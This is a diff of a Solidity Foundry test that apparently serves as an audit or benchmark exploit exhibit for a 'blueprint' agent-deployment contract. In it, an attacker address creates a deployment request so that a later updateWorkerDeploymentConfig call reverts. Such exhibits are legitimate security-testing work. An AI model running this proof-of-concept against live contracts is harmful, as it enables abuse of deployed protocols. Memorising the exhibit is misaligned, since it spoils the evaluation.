@@ -4,53 +4,59 @@ import "./ExhibitHarness.sol";
 import "../MockERC20.sol";
 
 contract Exploit_293_L09_r1 is ExhibitHarness {
-    address signer;
-    address relayer;
-    bytes32 pid;
-    string proposal = "proposal";
-    string url = "https://example.com";
+    address constant WORKER = address(0x4d6585D89F889F29f77fd7Dd71864269BA1B31df);
+    address constant USER1 = address(0x1234);
+    address constant ATTACKER = address(0xBAD);
 
     function exploit() internal override {
         _impact("token_decimals", 18);
-        _impact("cond_victim_signature", 1);
-
-        signer = vm.addr(0xA11CE);
-        relayer = address(0xBEEF);
-        _victim(signer);
-        _attacker(relayer);
+        _attacker(ATTACKER);
+        _victim(USER1);
         _protocol(address(blueprint));
 
-        _setupPayment();
-        pid = keccak256("proj1");
-        bytes32 requestID = _createWithSig();
-        _assertUpdateReverts(requestID);
-    }
-
-    function _setupPayment() private {
         blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
-        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 0);
-        mockToken.mint(signer, 1000e18);
-        vm.prank(signer);
+        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
+        blueprint.setUpdateCreateAgentTokenCost(address(mockToken), 100e18);
+
+        mockToken.mint(USER1, 1000e18);
+        vm.prank(USER1);
         mockToken.approve(address(blueprint), type(uint256).max);
-    }
 
-    function _createWithSig() private returns (bytes32) {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, url);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
-        bytes memory sig = abi.encodePacked(r, s, v);
-        vm.prank(relayer);
-        return blueprint.createAgentWithTokenWithSig(pid, proposal, workerAddress, url, address(mockToken), sig);
-    }
-
-    function _assertUpdateReverts(bytes32 requestID) private {
-        vm.prank(signer);
-        (bool ok, ) = address(blueprint).call(
-            abi.encodeWithSignature(
-                "updateWorkerDeploymentConfig(address,bytes32,bytes32,string)",
-                address(mockToken), pid, requestID, "updated"
-            )
+        (bytes32 pid1, bytes32 rid1) = _setupLegitRequest();
+        bytes memory dataBefore = abi.encodeWithSelector(
+            blueprint.updateWorkerDeploymentConfig.selector,
+            address(mockToken), pid1, rid1, "newconfig"
         );
-        assertFalse(ok, "update should revert if deploymentOwners not set");
+        vm.prank(USER1);
+        bool okBefore = _probe("updateConfig", address(blueprint), dataBefore);
+        assertTrue(okBefore, "before probe should succeed");
+
+        (bytes32 pid2, bytes32 rid2) = _attackerCreateRequest();
+
+        bytes memory dataAfter = abi.encodeWithSelector(
+            blueprint.updateWorkerDeploymentConfig.selector,
+            address(mockToken), pid2, rid2, "newconfig2"
+        );
+        vm.prank(ATTACKER);
+        bool okAfter = _probe("updateConfig", address(blueprint), dataAfter);
+        assertFalse(okAfter, "after probe should revert: deploymentOwners unset");
+    }
+
+    function _setupLegitRequest() internal returns (bytes32 pid, bytes32 rid) {
+        pid = keccak256("legit-project");
+        vm.prank(USER1);
+        rid = blueprint.createAgentWithToken(pid, "proposal", WORKER, "server", address(mockToken));
+        vm.prank(WORKER);
+        blueprint.submitProofOfDeployment(pid, rid, "proof");
+    }
+
+    function _attackerCreateRequest() internal returns (bytes32 pid, bytes32 rid) {
+        pid = keccak256("attack-project");
+        vm.prank(ATTACKER);
+        rid = blueprint.createProjectIDAndDeploymentRequest(pid, "proposal2", "server2");
+        vm.prank(WORKER);
+        blueprint.submitDeploymentRequest(pid, rid);
+        vm.prank(WORKER);
+        blueprint.submitProofOfDeployment(pid, rid, "proof2");
     }
 }
